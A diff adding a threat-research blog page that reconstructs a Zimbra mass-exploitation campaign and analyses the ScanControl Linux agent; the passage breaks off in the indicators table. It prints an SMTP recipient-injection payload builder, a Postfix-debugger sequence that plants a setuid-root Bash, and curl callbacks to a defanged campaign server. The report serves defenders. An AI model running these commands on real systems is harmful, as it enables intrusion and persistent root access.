@@ -1,0 +1,448 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Inside a Zimbra Mass-Exploitation Campaign: From SMTP Injection to the ScanControl Root Agent | Chicken0248</title>
+    <meta name="description" content="A DFIR-style reconstruction of a Zimbra mass-exploitation campaign that used SMTP injection, a setuid rootdoor, and a persistent custom Go agent called ScanControl." />
+    <meta property="og:type" content="article" />
+    <meta property="og:site_name" content="Chicken0248" />
+    <meta property="og:url" content="https://chicken0248.fyi/reports/zimbra-scancontrol-campaign/" />
+    <meta property="og:title" content="Inside a Zimbra Mass-Exploitation Campaign: From SMTP Injection to the ScanControl Root Agent" />
+    <meta property="og:description" content="A DFIR-style reconstruction of a Zimbra mass-exploitation campaign that used SMTP injection, a setuid rootdoor, and a persistent custom Go agent called ScanControl." />
+    <meta property="og:image" content="https://chicken0248.fyi/assets/reports/zimbra-scancontrol-campaign/cover.png" />
+    <meta name="twitter:card" content="summary_large_image" />
+    <meta name="twitter:site" content="@Chicken_0248" />
+    <meta name="twitter:title" content="Inside a Zimbra Mass-Exploitation Campaign: From SMTP Injection to the ScanControl Root Agent" />
+    <meta name="twitter:description" content="A DFIR-style reconstruction of a Zimbra mass-exploitation campaign that used SMTP injection, a setuid rootdoor, and a persistent custom Go agent called ScanControl." />
+    <meta name="twitter:image" content="https://chicken0248.fyi/assets/reports/zimbra-scancontrol-campaign/cover.png" />
+    <link rel="canonical" href="https://chicken0248.fyi/reports/zimbra-scancontrol-campaign/" />
+    <link rel="icon" href="/chicken0248.png" type="image/png">
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@400;500;600;700&display=swap" rel="stylesheet">
+    <script crossorigin src="https://unpkg.com/react@18/umd/react.production.min.js"></script>
+    <script crossorigin src="https://unpkg.com/react-dom@18/umd/react-dom.production.min.js"></script>
+    <script src="https://unpkg.com/@babel/standalone@7.29.2/babel.min.js"></script>
+    <script src="https://unpkg.com/lucide@1.14.0/dist/umd/lucide.min.js"></script>
+    <link rel="stylesheet" href="/themes/soc.css">
+    <script src="/themes/soc-theme.js"></script>
+    <script src="/themes/soc-nav.js"></script>
+    <script src="/themes/soc-components.js"></script>
+    <style>
+      @media (min-width:769px) and (max-width:1100px) {
+        .ir-cover-content { padding:18px; }
+        .ir-cover-title { display:none; }
+        .ir-cover img { max-height:none; height:auto; object-fit:contain; }
+        .ir-cover-overlay { display:none; }
+      }
+    </style>
+    <script type="application/ld+json">
+    {
+      "@context": "https://schema.org",
+      "@type": "BlogPosting",
+      "headline": "Inside a Zimbra Mass-Exploitation Campaign: From SMTP Injection to the ScanControl Root Agent",
+      "description": "A DFIR-style reconstruction of a Zimbra mass-exploitation campaign that used SMTP injection, a setuid rootdoor, and a persistent custom Go agent called ScanControl.",
+      "image": "https://chicken0248.fyi/assets/reports/zimbra-scancontrol-campaign/cover.png",
+      "author": { "@type": "Person", "name": "Chicken0248", "url": "https://chicken0248.fyi/" },
+      "publisher": { "@type": "Person", "name": "Chicken0248", "url": "https://chicken0248.fyi/" },
+      "datePublished": "2026-12-15",
+      "dateModified": "2026-12-15",
+      "mainEntityOfPage": { "@type": "WebPage", "@id": "https://chicken0248.fyi/reports/zimbra-scancontrol-campaign/" },
+      "url": "https://chicken0248.fyi/reports/zimbra-scancontrol-campaign/"
+    }
+    </script>
+</head>
+<body>
+    <a href="#main-content" class="sr-only focus:not-sr-only focus:absolute focus:top-4 focus:left-4 focus:z-[100] focus:bg-white focus:px-4 focus:py-2 focus:rounded-lg focus:shadow-lg focus:text-blue-600 focus:font-semibold">Skip to content</a>
+    <noscript><div style="font-family:system-ui,sans-serif;text-align:center;padding:2rem"><h1>JavaScript required</h1><p>This site requires JavaScript to display content.</p></div></noscript>
+    <div id="root"></div>
+
+    <script type="text/babel">
+        const { useState, useEffect, useRef } = React;
+        const { SocClock, Icon, ThemeToggle, CodeBlock: CB, Img: ImgBase, KeyTakeaways } = window.SocComponents;
+        const IMG = '/assets/reports/' + window.location.pathname.split('/').filter(p => p && p !== 'index.html').pop();
+
+        const ReportSection = ({ id, title, icon, children }) => (
+            <section id={id} className="ir-section" style={{marginBottom:'32px'}}>
+                <div className="ir-section-title"><div className="ir-section-icon"><Icon name={icon} className="w-4 h-4" style={{color:'var(--soc-rd)'}} /></div>{title}</div>
+                <div style={{display:'flex',flexDirection:'column',gap:'14px'}}>{children}</div>
+            </section>
+        );
+        const SubSection = ({ title, children }) => <div style={{display:'flex',flexDirection:'column',gap:'10px'}}><h3 className="ir-subsection">{title}</h3>{children}</div>;
+        const ReportTable = ({ headers, rows, compact }) => (
+            <div className="ir-table-wrap"><table className="ir-table" style={compact ? {fontSize:'11px'} : {}}>
+                <thead><tr>{headers.map((h, i) => <th key={i}>{h}</th>)}</tr></thead>
+                <tbody>{rows.map((row, i) => <tr key={i}>{row.map((cell, j) => <td key={j} dangerouslySetInnerHTML={{ __html: cell }}></td>)}</tr>)}</tbody>
+            </table></div>
+        );
+        const CodeBlock = (props) => <CB prefix="ir" {...props} />;
+        const B = ({ children }) => <strong>{children}</strong>;
+
+        const App = () => {
+            const tocItems = [
+                { id:'summary', label:'Case Summary', icon:'FileText' },
+                { id:'initial-access', label:'Initial Access', icon:'Globe' },
+                { id:'execution', label:'Execution', icon:'Terminal' },
+                { id:'persistence', label:'Persistence', icon:'Repeat' },
+                { id:'malware-analysis', label:'ScanControl Analysis', icon:'Bug' },
+                { id:'discovery', label:'Discovery', icon:'Search' },
+                { id:'cleanup', label:'Cleanup', icon:'Trash2' },
+                { id:'command-and-control', label:'Command and Control', icon:'Radio' },
+                { id:'timeline', label:'Timeline', icon:'Clock' },
+                { id:'indicators', label:'Indicators', icon:'AlertTriangle' },
+                { id:'detections', label:'Detections', icon:'Shield' },
+                { id:'appendix-attack', label:'MITRE ATT&CK', icon:'Crosshair' },
+                { id:'scope', label:'Scope', icon:'AlertOctagon' },
+            ];
+            return (
+                <div style={{minHeight:'100vh',background:'var(--soc-bg)'}}>
+                    <div className="soc-tb"><div className="soc-tb-row">
+                        <a href="/" className="soc-live" style={{textDecoration:'none',color:'inherit'}}>UPLINK</a>
+                        <span className="soc-crumb hidden md:flex">SOC <span style={{color:'var(--soc-ink4)',margin:'0 4px'}}>/</span><a href="/" style={{color:'var(--soc-ink3)',textDecoration:'none'}}>OPERATOR.PROFILE</a><span style={{color:'var(--soc-ink4)',margin:'0 4px'}}>/</span><a href="/reports/" style={{color:'var(--soc-ink3)',textDecoration:'none'}}>REPORTS</a><span style={{color:'var(--soc-ink4)',margin:'0 4px'}}>/</span><b>ZIMBRA-SCANCONTROL-CAMPAIGN</b></span>
+                        <span className="hidden md:flex" style={{marginLeft:'auto',gap:'8px',alignItems:'center'}}><span className="sev cyan"><span className="dot"></span>TLP:CLEAR</span><span className="sev amber"><span className="dot"></span>MASS EXPLOITATION</span></span>
+                        <span className="hidden md:block"><SocClock /></span><span style={{flex:1}} className="md:hidden" /><ThemeToggle />
+                    </div></div>
+
+                    <main id="main-content" className="soc-article soc-article-ir animate-fadeIn">
+                        <div className="ir-cover">
+                            <img src="/assets/reports/zimbra-scancontrol-campaign/cover.png" alt="Inside a Zimbra Mass-Exploitation Campaign: From SMTP Injection to the ScanControl Root Agent" />
+                            <div className="ir-cover-overlay" /><div className="ir-cover-content">
+                                <h1 className="ir-cover-title">Inside a Zimbra Mass-Exploitation Campaign: From SMTP Injection to the ScanControl Root Agent</h1>
+                                <div style={{display:'flex',flexWrap:'wrap',gap:'8px'}}><span className="sev cyan"><span className="dot"></span>Zimbra</span><span className="sev amber"><span className="dot"></span>Nov 2026</span><span className="sev cyan"><span className="dot"></span>TLP:CLEAR</span></div>
+                            </div>
+                        </div>
+
+                        <div className="ir-meta-grid" style={{marginBottom:'20px'}}>
+                            <div><div className="ir-meta-lbl">Platform</div><div className="ir-meta-val">Zimbra exploitation and ScanControl</div></div>
+                            <div><div className="ir-meta-lbl">Date of Report</div><div className="ir-meta-val">December 15, 2026</div></div>
+                            <div><div className="ir-meta-lbl">Prepared By</div><div className="ir-meta-val">Warawut Manosong (Chicken0248)</div></div>
+                            <div><div className="ir-meta-lbl">Classification</div><div className="ir-meta-val" style={{color:'var(--soc-cy)'}}>TLP:CLEAR</div></div>
+                        </div>
+
+                        <KeyTakeaways items={[
+                            "The threat actor submitted 2,783 SMTP payloads. The servers answered 2,558 of those attempts, but an SMTP response alone does not prove that the embedded command ran.",
+                            "The rootdoor script reported success 1,054 times after duplicate log entries were removed. Those callbacks came from 150 source IPs. The IP count is not a count of organizations.",
+                            "After creating the rootdoor, the threat actor used it to run the ScanControl installer as root. Local checks reported the agent active from 112 source IPs across 89 reported hostname strings.",
+                            "The custom Go agent survives reboot through a disguised systemd service or a SysV restart loop. It can run remote shell and scanning tasks, but the evidence contains no completed task results.",
+                            "CVE-2026-73570 is confirmed by NVD, the CVE record, CISA KEV, and Zimbra. The authoritative fixed baseline is Zimbra Collaboration 10.1.20, not the earlier version claimed by the exploit source.",
+                        ]} />
+
+                        <div className="ir-toc" style={{marginTop:'20px',marginBottom:'28px'}}><div className="ir-toc-title">Table of Contents</div><div style={{display:'grid',gridTemplateColumns:'repeat(auto-fill,minmax(200px,1fr))',gap:'2px'}}>{tocItems.map((item,i)=><a key={item.id} href={`#${item.id}`} className="ir-toc-item"><Icon name={item.icon} className="w-3.5 h-3.5" style={{color:'var(--soc-ink4)'}} /><span className="ir-toc-num">{i+1}.</span><span>{item.label}</span></a>)}</div></div>
+
+                        <ReportSection id="summary" title="Case Summary" icon="FileText">
+                            <p className="ir-p">The campaign began with a custom SMTP client. It placed a shell command inside a crafted <code className="ir-c">RCPT TO</code> address. A vulnerable Zimbra server wrote that address to its mail log. The SNMP notification process then treated part of the log entry as a shell command. This vulnerability is CVE-2026-73570. It affects vulnerable Zimbra Collaboration installations that have the optional SNMP component installed and notifications enabled.</p>
+                            <p className="ir-p">The preserved run contains 2,783 target entries. The SMTP client recorded 2,558 as delivered. Here, “delivered” only means the server answered the <code className="ir-c">RCPT TO</code> command. Even a rejection can still write the crafted address to the log. A later callback is needed to show that the embedded command actually ran.</p>
+                            <p className="ir-p">The first downloaded script ran as the Unix account <code className="ir-c">zimbra</code>. It abused passwordless sudo and Postfix’s debugger setting to create <code className="ir-c">/opt/zimbra/.rbash</code>, a setuid copy of Bash. After the attempt, the script checked the new file. If the rootdoor was ready, it reported success to the campaign server. If the file was missing or could not run, it reported failure. The next script used successful rootdoors to run the ScanControl installer as root.</p>
+                            <p className="ir-p">ScanControl is a stripped, static Go agent for x86-64 Linux. Its installer includes Nmap, Masscan and NSE scripts. It survives reboot as <code className="ir-c">fmwud</code> on systemd hosts or through a restart loop on older SysV systems. The agent can accept shell and scanning tasks. I found no panel data, task output, shell transcript or scan result showing that those features were used.</p>
+                            <figure className="ir-figure"><div style={{overflowX:'auto'}}><img src={IMG + '/workshop-diagram.svg'} alt="Attack chain from SMTP injection through Zimbra service-account execution, setuid rootdoor creation, ScanControl installation and persistent agent control traffic" style={{minWidth:'1100px',width:'100%'}} loading="lazy" /></div><figcaption>Figure 1: The campaign chain reconstructed from the exploit, rootdoor scripts, installer and callbacks. Remote shell and scanning are capabilities, not observed activity. <a href={IMG + '/workshop-diagram.svg'} target="_blank" rel="noopener noreferrer" style={{color:'var(--soc-cy)'}}>Open full size</a>.</figcaption></figure>
+                        </ReportSection>
+
+                        <ReportSection id="initial-access" title="Initial Access" icon="Globe">
+                            <p className="ir-p">The exploit builds an email recipient that looks like a Zimbra service-status log message. Inside that recipient, it places a command in <code className="ir-c">$(...)</code>. The vulnerable SNMP notification path passes the captured text to a shell.</p>
+                            <p className="ir-p">NVD and the official CVE record confirm the affected configuration. CISA added CVE-2026-73570 to its Known Exploited Vulnerabilities catalog. Zimbra fixed the issue in Collaboration 10.1.20.</p>
+                            <p className="ir-p">The important part is the text inside the recipient address. The attacker makes the logged recipient look like a Zimbra service-status notification, but places a shell command inside <code className="ir-c">$(...)</code>. The vulnerable SNMP helper later treats that captured text as part of a shell command.</p>
+                            <figure className="ir-figure initial-access-payload"><CodeBlock language="Relevant exploit path (abridged and redacted)">{String.raw`def build_rcpt(cmd, rcpt_domain="<recipient domain>"):
+    trailer = " changed from stopped to running"
+
+    # Re-wrap commands that would break SMTP quoting.
+    if any(c in cmd for c in ('"', '\\')) or not cmd.isascii() or len(cmd) > 180:
+        cmd = "echo " + base64.b64encode(cmd.encode()).decode() \
+              + "|base64 -d|bash"
+
+    # This text is written as the SMTP recipient and matches the
+    # service-status line consumed by the vulnerable SNMP path.
+    local = f"x: Service status change: x $({cmd}){trailer}"
+    return f'"{local}"@{rcpt_domain}'
+
+
+def send_payload(sock, cmd):
+    rcpt = build_rcpt(cmd)
+    smtp_cmd(sock, b"EHLO <redacted sender>")
+    smtp_cmd(sock, b"MAIL FROM:<noreply@<redacted domain>>")
+    response = smtp_cmd(sock, f"RCPT TO:<{rcpt}>".encode())
+
+    # The exploit marks any RCPT response as delivered because the
+    # crafted address may still be logged even when SMTP rejects it.
+    delivered = True
+    return delivered, response
+
+
+# Result interpretation used in this report:
+# delivered SMTP response  !=  command execution
+# rootdoor callback         ==  execution reached the next stage`}</CodeBlock><figcaption>The complete relevant path, reconstructed from <code>build_rcpt()</code> and <code>send_payload()</code>. Retry and TLS handling are omitted. Recipient domains, sender values and commands are replaced.</figcaption></figure>
+                            <ReportTable compact headers={['Campaign metric','Recalculated result','What it means']} rows={[
+                                ['Target entries','2,783','Entries submitted during the preserved mass run.'],
+                                ['Delivered attempts','2,558','SMTP delivery records. This is not the number of successful commands.'],
+                                ['Successful rootdoor events','1,054 deduplicated callbacks','Callbacks emitted after the setuid rootdoor passed the script check.'],
+                                ['Rootdoor callback sources','150 source IPs and 120 reported hostname strings','Several observations can belong to the same organization, so neither number is an organization count.'],
+                            ]} />
+                        </ReportSection>
+
+                        <ReportSection id="execution" title="Execution and Privilege Escalation" icon="Terminal">
+                            <p className="ir-p">The injected command ran under the Unix account <code className="ir-c">zimbra</code>. One callback reported <code className="ir-c">uid=997(zimbra)</code>. Another host used UID 994, so the number varies between installations. The account name is the important part. Zimbra uses it to run much of the software under <code className="ir-c">/opt/zimbra</code>.</p>
+                            <p className="ir-p">The privilege-escalation script created a small debugger script. It then used passwordless sudo to change Postfix’s <code className="ir-c">debugger_command</code> and start the privileged pickup service in debug mode. The pickup service ran the debugger script as root.</p>
+                            <p className="ir-p">The debugger script copied <code className="ir-c">/bin/bash</code> to <code className="ir-c">/opt/zimbra/.rbash</code> and set mode 4755. This made the new file a setuid-root shell. The script restored the Postfix settings after the attempt.</p>
+                            <figure className="ir-figure"><CodeBlock language="Rootdoor creation and result check (abridged)">{String.raw`printf '#!/bin/sh\ncp /bin/bash /opt/zimbra/.rbash\nchmod 4755 /opt/zimbra/.rbash\n' > /dev/shm/dbg.sh
+chmod +x /dev/shm/dbg.sh
+
+PC=/opt/zimbra/common/sbin/postconf
+[ -x "$PC" ] || PC=/opt/zimbra/postfix/sbin/postconf
+PF=$(dirname "$PC")/postfix
+
+sudo -n "$PC" -e 'debugger_command=/dev/shm/dbg.sh'
+sudo -n "$PC" -Me 'pickup/unix=pickup unix n - n 60 1 pickup -D'
+sudo -n "$PF" reload
+
+sleep 3
+sudo -n "$PC" -Me 'pickup/unix=pickup unix n - n 60 1 pickup'
+sudo -n "$PC" -e 'debugger_command=PATH=/bin:/usr/bin:/usr/local/bin:/usr/X11R6/bin ddd $daemon_directory/$process_name $process_id & sleep 5'
+sudo -n "$PF" reload
+rm -f /dev/shm/dbg.sh
+
+if [ -x /opt/zimbra/.rbash ]; then
+    result=RBOK
+else
+    result=RBFAIL
+fi
+curl "hxxp://191[.]44[.]37[.]115/rep-$result-<redacted host facts>"`}</CodeBlock><figcaption>The operational rootdoor sequence from the campaign script. Only callback host facts are removed; the campaign server is defanged.</figcaption></figure>
+                            <p className="ir-p">The callback used two short status codes. <code className="ir-c">RBOK</code> reported that <code className="ir-c">/opt/zimbra/.rbash</code> existed and could run. <code className="ir-c">RBFAIL</code> reported that this check did not pass. After duplicate log records were removed, 1,054 callbacks reported a working rootdoor. They came from 150 source IPs.</p>
+                            <p className="ir-p">The files also contain a second privilege-escalation method that loads a malicious module through Zimbra’s LDAP daemon. The evidence shows how that method was meant to work, but not how often it succeeded. I therefore use only the Postfix <code className="ir-c">RBOK</code> callbacks for the campaign-wide rootdoor count.</p>
+                        </ReportSection>
+
+                        <ReportSection id="persistence" title="Persistence" icon="Repeat">
+                            <p className="ir-p">The installer script first checked for <code className="ir-c">/opt/zimbra/.rbash</code>. If the rootdoor was missing, it stopped and sent an <code className="ir-c">inst-NORB</code> callback. If the rootdoor existed, the script used <code className="ir-c">.rbash -p</code> to keep root privileges while starting the installer. It selected a systemd or SysV installation path based on the host.</p>
+                            <p className="ir-p">The complete installer contains 1,133 files. It places the Go agent in <code className="ir-c">/opt/scancontrol-agent</code> and keeps its working data in <code className="ir-c">/var/lib/scancontrol-agent</code>. It also gives the bundled Masscan binary permission to send raw network packets. On systemd hosts, the service is named <code className="ir-c">fmwud</code> and restarts automatically.</p>
+                            <figure className="ir-figure"><CodeBlock language="Agent installation and status callback (redacted)">{String.raw`rootdoor=/opt/zimbra/.rbash
+[ -x "$rootdoor" ] || callback "inst-NORB-<hostname>"
+
+# systemd branch
+fetch "<installer script>" to <shared-memory path>
+$rootdoor -p -c "<python> -c 'setuid(0); setgid(0); run installer'"
+state=$($rootdoor -p -c 'systemctl is-active fmwud')
+callback "inst-$state-systemd-<hostname>"
+
+# legacy branch creates /etc/init.d/scag and S99scag links.`}</CodeBlock><figcaption>The install wrapper reconstructed from the systemd and legacy scripts. Download locations and hostnames are replaced.</figcaption></figure>
+                            <ReportTable compact headers={['Install state','Deduplicated callbacks','Distinct source IPs','Distinct reported hostname strings']} rows={[
+                                ['Active','1,039','112','89'],
+                                ['Inactive','142','43','33'],
+                            ]} />
+                            <p className="ir-p">After installation, the script checked the local service or process. It reported <code className="ir-c">active</code> when that check passed and <code className="ir-c">inactive</code> when it failed. An active result shows that the agent was running locally. It does not show that the agent registered with its control server or completed a task.</p>
+                        </ReportSection>
+
+                        <ReportSection id="malware-analysis" title="ScanControl Agent Analysis" icon="Bug">
+                            <p className="ir-p">ScanControl is a 64-bit Linux agent written in Go. The binary is statically linked, so it carries most of its required libraries inside the file. It is also stripped, and most application function names were deliberately replaced or removed. The remaining Go function table still contains 6,868 records, which was enough to trace the main control paths by address and by the strings each function uses.</p>
+
+                            <SubSection title="How the agent communicates">
+                                <p className="ir-p">At startup, the agent loads its embedded configuration, locks its local result queue, and selects a control route. The main HTTPS workflow has separate endpoints for registration, heartbeat, task polling and result reporting. A shared HTTP routine handles those requests.</p>
+                                <ReportTable compact headers={['Function','Endpoint or evidence','Purpose']} rows={[
+                                    ['Registration','<code>/api/agents/register</code>','Enroll the agent and receive its initial routes and timing settings.'],
+                                    ['Heartbeat','<code>/api/agent/heartbeat</code>','Report that the agent is alive and receive updated directives.'],
+                                    ['Task polling','<code>/api/agent/poll</code>','Request work from the control service.'],
+                                    ['Result reporting','<code>/api/agent/report</code>','Return task status, output and errors.'],
+                                    ['Health check','<code>/api/health</code>','Test whether a configured HTTPS route is usable.'],
+                                ]} />
+                                <p className="ir-p">The embedded configuration contains a private certificate authority and a client certificate with its private key. Static code parses both before building the TLS client. This supports mutual TLS, where the agent verifies the server and also presents its own certificate. The agent additionally uses a bearer token after enrollment.</p>
+                            </SubSection>
+
+                            <SubSection title="Task dispatcher">
+                                <p className="ir-p">The polling loop passes each assignment to a central dispatcher. The dispatcher has separate handlers for scanning, credential testing, self-update and shell commands. The embedded setting <code className="ir-c">allow_shell=true</code> enables shell work. The shell path uses <code className="ir-c">/bin/sh</code> and records standard output, standard error, exit status, timeout and truncation state.</p>
+                                <ReportTable compact headers={['Task family','Static evidence','What the agent can do']} rows={[
+                                    ['Remote shell','Shell dispatcher, <code>/bin/sh</code>, command timeout and output-limit checks','Run a supplied command as the account that owns the service. In this campaign the installer ran the service as root.'],
+                                    ['Network scan','Nmap and Masscan handlers, XML and JSON parsers, service and version fields','Discover open ports and enrich them with service, version, web and CPE information.'],
+                                    ['Credential testing','Brute-force dispatcher, credential-pair structures and protocol-specific validation','Test supplied usernames and passwords against supported services.'],
+                                    ['Self-update','Manifest and download endpoints, size and checksum fields, backup and activation paths','Download a new build, verify it, preserve the previous binary and restart through the service manager.'],
+                                ]} />
+                                <p className="ir-p">The credential-testing code clearly supports SSH, FTP, RDP and a full HTTP or HTTPS Outlook Web Access URL. SMTP, POP3 and IMAP login exchanges are also present. Other protocol names occur in the binary, but the static evidence does not prove that every listed name has a working task module.</p>
+                            </SubSection>
+
+                            <SubSection title="Scanning workflow and safeguards">
+                                <p className="ir-p">The scan handler can run Masscan for fast SYN discovery and pass the resulting hosts and ports into Nmap. Nmap options in the code cover host discovery bypass, TCP connection scans, service detection, XML output and per-host timeouts. The agent parses Nmap host, address, port, service, product, version and CPE fields. If WhatWeb is installed, it can add web-technology details.</p>
+                                <p className="ir-p">The code also limits what a task can request. A target list may expand to no more than 64 addresses after DNS resolution. The embedded defaults permit one concurrent slot and a maximum scan rate of 50. The agent rejects hosts or ports that fall outside the assigned scope, checks result coverage, limits command output, and enforces minimum timeouts and chunk limits for credential testing.</p>
+                            </SubSection>
+
+                            <SubSection title="Offline queue and route recovery">
+                                <p className="ir-p">Task results are written to JSON files under <code className="ir-c">/var/lib/scancontrol-agent/spool</code>. The agent uses a lock so only one process owns that queue. A result being sent is renamed with a <code className="ir-c">.running.json</code> suffix. If the agent stops before delivery finishes, the report is retained and retried. This provides at-least-once delivery rather than relying on an in-memory queue.</p>
+                                <p className="ir-p">HTTPS is the normal task channel. MQTT is a recovery mechanism, not the primary command channel. When the configured HTTPS routes fail for long enough, the agent can query public MQTT brokers for a signed route update. The verifier checks the message version, sequence number, issue time, route count and duplicates before accepting it. The previous HTTPS route is retained as a fallback.</p>
+                            </SubSection>
+
+                            <SubSection title="Installer and persistence package">
+                                <p className="ir-p">The complete installer is a shell self-extractor containing 1,133 files and about 66 MB of unpacked data. Most of that data is the private scanning runtime: the agent, Masscan, Nmap libraries, 604 Nmap Scripting Engine scripts and 146 Lua files. The installer validates staged components before replacing an existing installation.</p>
+                                <p className="ir-p">On systemd hosts, the installer writes <code className="ir-c">fmwud.service</code>, waits for the network, restarts the process after five seconds, and starts it during normal multi-user boot. The unrelated service name resembles a firmware-update daemon. On older SysV init systems, a separate campaign script creates <code className="ir-c">/etc/init.d/scag</code> and a loop that restarts the agent ten seconds after it exits.</p>
+                                <p className="ir-p">Updates preserve the agent identity, queued reports, service user and previous binary. If an update begins from the agent’s own remote shell, the installer detaches into a temporary systemd unit so stopping the old service does not kill the update. There is no uninstall path in the package.</p>
+                            </SubSection>
+
+                            <SubSection title="What the evidence does not show">
+                                <p className="ir-p">The static analysis proves that these code paths exist. The campaign callbacks prove that the agent was installed and running locally on a subset of hosts. I found no collected task file, queued report, shell transcript, scan output, credential-test result, update record or MQTT recovery message. The evidence therefore does not show that the threat actor used ScanControl to issue commands or scan networks after installation.</p>
+                            </SubSection>
+                        </ReportSection>
+
+                        <ReportSection id="discovery" title="Discovery and Reconnaissance" icon="Search">
+                            <p className="ir-p">After gaining root access, the threat actor ran two standalone reconnaissance scripts on selected mail servers. The first gathered a compact profile: hostname, mail domains, account count, Zimbra version, web listeners, container count and directory names under <code className="ir-c">/opt</code>, <code className="ir-c">/srv</code> and <code className="ir-c">/home</code>.</p>
+                            <p className="ir-p">The second script collected more detail. It recorded listening sockets, running processes, Zimbra service status, home-directory listings, cron configuration, accounts with login shells, container status and network listeners.</p>
+                            <p className="ir-p">The scripts returned the output one line at a time. Each line was cleaned and placed inside an HTTP request path. The logs contain 295 deduplicated callbacks from these scripts across two source IPs. Hostnames, usernames, paths, addresses and command output are withheld.</p>
+                            <figure className="ir-figure"><CodeBlock language="Recon callback pattern (victim data replaced)">{String.raw`echo "==SOCKETS=="
+<list listening sockets>
+echo "==PROCESSES=="
+<list selected processes>
+echo "==SERVICES=="
+<query Zimbra service state>
+echo "==CRON=="
+<read cron configuration>
+
+each output line -> hxxp://<staging host>/rc2-<host>-<sequence>-<sanitized line>`}</CodeBlock><figcaption>The recon script’s collection categories and callback format. All returned victim data is replaced.</figcaption></figure>
+                            <p className="ir-p">These callbacks prove that the standalone recon scripts ran and returned output. They show local host discovery, not network scanning.</p>
+                        </ReportSection>
+
+                        <ReportSection id="cleanup" title="Cleanup and Trace Removal" icon="Trash2">
+                            <p className="ir-p">The campaign included a cleanup script named <code className="ir-c">zclean.sh</code>. It removed temporary exploit scripts, downloaded installer fragments, logs, the alternate LDAP module and related files from <code className="ir-c">/dev/shm</code> and <code className="ir-c">/tmp</code>.</p>
+                            <p className="ir-p">The script deliberately kept the two long-term access mechanisms. It did not remove <code className="ir-c">/opt/zimbra/.rbash</code> or the ScanControl installation. Cleanup therefore reduced the obvious staging evidence while preserving the rootdoor and agent.</p>
+                            <figure className="ir-figure"><CodeBlock language="Cleanup script (abridged)">{String.raw`# cleanup exploit artifacts (keep agent + rootdoor)
+rm -rf /dev/shm/z*.sh /dev/shm/sai*.log /dev/shm/sai.part.* \
+       /dev/shm/ag.sh /dev/shm/evil.so /dev/shm/slapd.conf \
+       /dev/shm/pwn.sh /tmp/evil.so /tmp/slapd.conf /tmp/pwn.sh
+
+hostname_key=$(hostname | tr "." "_")
+curl -sm8 "hxxp://191[.]44[.]37[.]115/clean-$hostname_key"`}</CodeBlock><figcaption>The campaign cleanup script with the server defanged. The comment explicitly says to retain the agent and rootdoor.</figcaption></figure>
+                            <p className="ir-p">The preserved logs contain 716 deduplicated cleanup callbacks from 132 source IPs. The first appeared on November 19 at 00:45 UTC. The last appeared on November 27 at 21:26:37 UTC, three seconds after the final active-agent callback.</p>
+                        </ReportSection>
+
+                        <ReportSection id="command-and-control" title="Command and Control" icon="Radio">
+                            <p className="ir-p">The agent’s primary HTTPS control address is <code className="ir-c">musiccorner[.]site</code>. Its fallback is <code className="ir-c">marketzone[.]website</code>. Its API strings cover registration, heartbeat, task polling, result reporting, updates and health checks. It can also discover a route through public MQTT brokers on TCP 1883.</p>
+                            <p className="ir-p">The configuration enables remote shell tasks with <code className="ir-c">allow_shell</code>. The installer bundles Nmap, Masscan and NSE scripts, and it can optionally install WhatWeb. Other strings describe scanning, credential-brute-force tasks, offline result storage and self-update.</p>
+                            <figure className="ir-figure"><CodeBlock language="ScanControl configuration (secrets removed)">{String.raw`{
+  "primary": "hxxps://musiccorner[.]site:443",
+  "fallback": "hxxps://marketzone[.]website:443",
+  "rendezvous_brokers": [
+    "broker[.]hivemq[.]com:1883",
+    "broker[.]emqx[.]io:1883",
+    "test[.]mosquitto[.]org:1883"
+  ],
+  "spool": "/var/lib/scancontrol-agent/spool",
+  "max_rate": 50,
+  "slots": 1,
+  "allow_shell": true,
+  "credentials_and_private_material": "<present, not reproduced>"
+}`}</CodeBlock><figcaption>The embedded configuration with network indicators defanged. The MQTT topic, enrollment material, certificates and keys are removed.</figcaption></figure>
+                            <p className="ir-p">No collected file shows a completed shell command, scan task, brute-force task or result upload. These are implant capabilities, not observed post-install activity.</p>
+                        </ReportSection>
+
+                        <ReportSection id="timeline" title="Timeline" icon="Clock">
+                            <ReportTable compact headers={['Date and time (UTC)','Evidence-backed event']} rows={[
+                                ['2026-10-20 07:22:50','The embedded ScanControl certificate authority became valid. This is the earliest dated artifact in the agent.'],
+                                ['2026-11-17 09:42:28','The gzip header inside the complete ScanControl installer records this packaging time.'],
+                                ['2026-11-17 10:11:19','The campaign exclusion list was last modified. It already contained 149 of the 150 later rootdoor-callback IPs and all 112 later active-agent IPs. This indicates prior campaign tracking, but does not establish when each host was compromised.'],
+                                ['2026-11-17 13:18:18','The preserved SMTP run began with 2,783 target entries and 40 worker threads. It produced 2,558 delivered-attempt records.'],
+                                ['2026-11-18 10:47:54','The version 3 SMTP exploit was last modified.'],
+                                ['2026-11-18 22:38:05','The Postfix privilege-escalation script was staged. The first working-rootdoor callbacks followed at 22:38:27.'],
+                                ['2026-11-18 22:40:55','The first ScanControl installation-status callbacks appeared. An inactive result arrived first, followed by the first active result one second later.'],
+                                ['2026-11-18 23:01:00','The first full-installer chunk was staged. Additional files for the alternate LDAP privilege-escalation method followed later that hour.'],
+                                ['2026-11-19 08:12:39','The first standalone reconnaissance callbacks began returning local host information.'],
+                                ['2026-11-19 09:07:51','The larger reconnaissance script began returning line-by-line command output.'],
+                                ['2026-11-19 00:45:00','The first cleanup callback was recorded after temporary exploit and installer files were removed.'],
+                                ['2026-11-19','This was the peak recorded day: 916 deduplicated working-rootdoor callbacks and 912 active-agent callbacks.'],
+                                ['2026-11-27 21:23:29','The last working-rootdoor callback in the preserved logs was recorded.'],
+                                ['2026-11-27 21:26:34','The last active-agent callback in the preserved logs was recorded.'],
+                                ['2026-11-27 21:26:37','The last cleanup callback was recorded three seconds later.'],
+                                ['2026-11-28 14:25:37','The evidence was collected for analysis.'],
+                            ]} />
+                        </ReportSection>
+
+                        <ReportSection id="indicators" title="Indicators" icon="AlertTriangle">
+                            <SubSection title="Network Indicators">
+                            <ReportTable compact headers={['Indicator (defanged)','Port','Role','Evidence / context']} rows={[
+                                ['<code>191[.]44[.]37[.]115</code>','80, 443','Payload delivery and callback collection','Rootdoor, installer and recon scripts use this host. Port 443 is used for plain HTTP in the installer path.'],
